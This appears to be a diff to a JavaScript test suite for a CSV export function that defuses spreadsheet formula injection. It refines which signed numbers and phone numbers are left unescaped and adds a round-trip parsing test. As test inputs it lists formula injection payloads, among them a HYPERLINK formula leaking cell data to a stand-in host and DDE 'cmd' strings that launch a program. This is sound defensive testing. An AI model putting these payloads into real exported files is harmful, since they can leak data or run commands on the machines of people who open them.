@@ -18,7 +18,7 @@
  */
 const fs = require('node:fs');
 const path = require('node:path');
-const { csvSafeCell, csvGuarded, csvCellText, csvQuoted, csvText, csvValue, csvFileText, CSV_BOM } = require('./csv-download.build.cjs');
+const { csvSafeCell, csvGuarded, csvCellText, csvQuoted, csvText, csvValue, csvFileText, csvIsPlainSignedValue, CSV_BOM } = require('./csv-download.build.cjs');
 
 let passed = 0;
 let failed = 0;
@@ -29,10 +29,25 @@ const is = (name, actual, expected) => {
 };
 
 /* ---- the rule --------------------------------------------------------------- */
-const runs = (cell) => typeof cell === 'string' && /^\s*[=+\-@＝＋－＠]/.test(cell);
+/* A cell a spreadsheet would run: it begins (behind any white space) with a
+   formula character, and is not just a signed figure or a phone number. */
+const harmless = (cell) => /^[+-]\d+(\.\d+)?$/.test(cell) || /^\+\d([\d ]*\d)?$/.test(cell);
+const runs = (cell) => typeof cell === 'string' && /^\s*[=+\-@＝＋－＠]/.test(cell) && !harmless(cell);
 
-for (const formula of ['=1+1', '+12125550100', '-2+3', '@SUM(A1)', '=HYPERLINK("https://evil.invalid/?"&A1,"Open")', '=cmd|\' /C calc\'!A0']) {
+for (const formula of ['=1+1', '-2+3', '@SUM(A1)', '=HYPERLINK("https://evil.invalid/?"&A1,"Open")', '=cmd|\' /C calc\'!A0', '+1+cmd|\' /C calc\'!A0']) {
   is(`${JSON.stringify(formula)} is written as text`, csvSafeCell(formula), `'${formula}`);
+}
+
+/* TWO KINDS OF CELL THAT BEGIN WITH A SIGN AND ARE LEFT ALONE. They cannot call
+   anything, and the apostrophe does harm: it shows in the spreadsheet and it
+   breaks the file when it is imported again. */
+for (const figure of ['-12.50', '+5', '-1', '+0.007', '-1000000', '+16146359495', '+44 20 7946 0000', '+1 614 635 9495', '+1']) {
+  is(`${JSON.stringify(figure)} is only a figure or a phone number: written as it is`, [csvSafeCell(figure), csvIsPlainSignedValue(figure)], [figure, true]);
+}
+/* ...and "only" is exact. A sign followed by anything that is not a plain
+   number is guarded like everything else. */
+for (const not of ['-2+3', '+1+1', '-5%', '+5%', '-1e5', '+1 (614) 635-9495', '+1-614-635-9495', '-12,500.00', '-.5', '+', '-', '--1', '+-1', '-1.', '+1.2.3', '-12.50 ', ' -12.50', '+1614 ', '+ 1614', '-1 2', '+1614x', '-1;2', '+1\n2', '＋5', '－12.50', '+16146359495=1']) {
+  is(`${JSON.stringify(not)} is not: it is written as text`, [csvSafeCell(not), csvIsPlainSignedValue(not)], [`'${not}`, false]);
 }
 /* What the older rule in two exports walked past. */
 is('a formula behind a space', csvSafeCell(' =1+1'), "' =1+1");
@@ -46,21 +61,82 @@ is('a cell that begins with a tab, a return or a line feed, whatever follows', [
 /* What must be left alone. */
 is('ordinary text', ['Ada Lovelace', 'a=b', '1+1', 'e-mail', 'x@example.invalid', '', ' leading space', '2026-10-02', '(212) 555-0100'].map(csvSafeCell), ['Ada Lovelace', 'a=b', '1+1', 'e-mail', 'x@example.invalid', '', ' leading space', '2026-10-02', '(212) 555-0100']);
 is('a real number stays a number, negative or not', [csvSafeCell(-1.5), csvSafeCell(0), csvSafeCell(42), typeof csvSafeCell(-1.5)], [-1.5, 0, 42, 'number']);
-is('a number that arrives as text is text', csvSafeCell('-1.5'), "'-1.5");
+is('a figure that arrives as text and is only a figure is left alone too', [csvSafeCell('-1.5'), csvSafeCell('42'), csvSafeCell('1.5')], ['-1.5', '42', '1.5']);
 is('nothing is nothing', [csvSafeCell(null), csvSafeCell(undefined), csvSafeCell(true)], [null, undefined, true]);
 is('guarding twice changes nothing more', csvSafeCell(csvSafeCell('=1+1')), "'=1+1");
 
 is('any value as guarded text', [csvGuarded('=1'), csvGuarded(-2.5), csvGuarded(null), csvGuarded(undefined), csvGuarded(false), csvGuarded('plain'), csvGuarded({ toString: () => '@x' })], ["'=1", '-2.5', '', '', 'false', 'plain', "'@x"]);
 is('quoted only where it has to be', [csvCellText('=a,b'), csvCellText('Ada'), csvCellText(-3), csvCellText('say "hi"')], ['"\'=a,b"', 'Ada', '-3', '"say ""hi"""']);
-is('always quoted, for the writers that quote every cell', [csvQuoted('+44'), csvQuoted('Ada "the first"'), csvQuoted(7), csvQuoted(null)], ['"\'+44"', '"Ada ""the first"""', '"7"', '""']);
+is('always quoted, for the writers that quote every cell', [csvQuoted('+44'), csvQuoted('+44x'), csvQuoted('Ada "the first"'), csvQuoted(7), csvQuoted(null)], ['"+44"', '"\'+44x"', '"Ada ""the first"""', '"7"', '""']);
 
 /* The shared writer guards every cell, so everything that uses it is covered. */
 {
   const text = csvText(['Name', 'Note', 'Balance'], [['=HYPERLINK("x")', ' @SUM(1)', -12.5], ['Ada, Countess', 'fine', 3]]);
   is('the shared writer guards each cell and leaves a figure a figure', text, 'Name,Note,Balance\n"\'=HYPERLINK(""x"")",\' @SUM(1),-12.5\n"Ada, Countess",fine,3');
-  is('no cell it writes is one a spreadsheet would run', text.split('\n').slice(1).flatMap((line) => line.split(',')).filter((cell) => runs(cell.replace(/^"/, ''))).filter((cell) => !/^-?\d/.test(cell)), []);
+  is('no cell it writes is one a spreadsheet would run', text.split('\n').slice(1).flatMap((line) => line.split(',')).filter((cell) => runs(cell.replace(/^"/, ''))), []);
   is('the file is the same text behind the byte-order mark', csvFileText(['a'], [['=b']]), `${CSV_BOM}a\n'=b`);
   is('quoting itself is unchanged', [csvValue('plain'), csvValue('a,b'), csvValue(0)], ['plain', '"a,b"', '0']);
+}
+
+/* ---- the round trip ---------------------------------------------------------- */
+/* Thirty-three cells written by the shared writer and read back by a CSV
+   reader: commas, quotes, CR and LF inside a cell, formulas - plain, behind
+   white space, in full-width signs - and the two kinds that are left alone.
+   Every cell must come back as exactly what went in, or as that with ONE
+   apostrophe in front where a spreadsheet would have run it; and nothing that
+   comes back may be something a spreadsheet would run. */
+{
+  /* RFC 4180: quoted cells, doubled quotes, line breaks inside quotes. */
+  const parse = (text) => {
+    const table = [[]];
+    let cell = '';
+    let quoted = false;
+    for (let i = 0; i < text.length; i += 1) {
+      const ch = text[i];
+      if (quoted) {
+        if (ch === '"' && text[i + 1] === '"') { cell += '"'; i += 1; }
+        else if (ch === '"') quoted = false;
+        else cell += ch;
+      } else if (ch === '"') quoted = true;
+      else if (ch === ',') { table[table.length - 1].push(cell); cell = ''; }
+      else if (ch === '\n') { table[table.length - 1].push(cell); cell = ''; table.push([]); }
+      else cell += ch;
+    }
+    table[table.length - 1].push(cell);
+    return table;
+  };
+
+  const KEPT = [
+    'Ada Lovelace', 'Lovelace, Ada', 'Ada "the first" Lovelace', 'line one\nline two', 'line one\r\nline two', 'a,"b",\nc',
+    '', ' padded ', 'x@example.invalid', 'a=b', '1+1', '2026-10-02',
+    '-12.50', '+5', '+16146359495', '+44 20 7946 0000', '42',
+  ];
+  const GUARDED = [
+    '=1+1', '+1+1', '-2+3', '@SUM(A1:A9)', '=HYPERLINK("https://evil.invalid/?"&A1,"Open, please")',
+    ' =1+1', '\t=1+1', '\n=1+1', '\r\n@SUM(A1)', ' =1+1', '  -2+3',
+    '＝1+1', '＋1+1', '－2+3', '＠SUM(A1)', '+1 (614) 635-9495',
+  ];
+  const cells = [...KEPT, ...GUARDED];
+  is('thirty-three cells', cells.length, 33);
+
+  /* One row of all of them, and one cell a row, so a cell cannot hide behind a neighbour. */
+  const head = cells.map((_, i) => `c${i + 1}`);
+  const back = parse(csvText(head, [cells, ...cells.map((cell) => [cell])]));
+  is('the row count survives line breaks inside cells', back.length, 2 + cells.length);
+  is('the head comes back as written', back[0], head);
+  const expected = [...KEPT, ...GUARDED.map((cell) => `'${cell}`)];
+  is('every cell comes back as it went in, or with one apostrophe where it would have been run', back[1], expected);
+  is('and the same, one cell a row', back.slice(2).map((row) => row[0]), expected);
+  is('nothing that comes back is something a spreadsheet would run', back.slice(1).flat().filter(runs), []);
+  is('what was kept is kept exactly: no apostrophe on a name, a figure or a phone number', back[1].slice(0, KEPT.length).filter((cell, i) => cell !== KEPT[i]), []);
+  /* Imported again and exported again, the file does not grow apostrophes. */
+  const again = parse(csvText(head, [back[1]]));
+  is('a second trip changes nothing', again[1], back[1]);
+  /* The same through the writers that quote every cell. */
+  const quotedBack = parse(cells.map((cell) => csvQuoted(cell)).join(','));
+  is('the always-quoted writer round-trips the same way', quotedBack[0], expected);
+  /* Real numbers are never touched. */
+  is('figures as numbers come back as the same figures', parse(csvText(['n'], [[-12.5], [0], [3]])).slice(1).map((row) => row[0]), ['-12.5', '0', '3']);
 }
 
 /* ---- the walk --------------------------------------------------------------- */
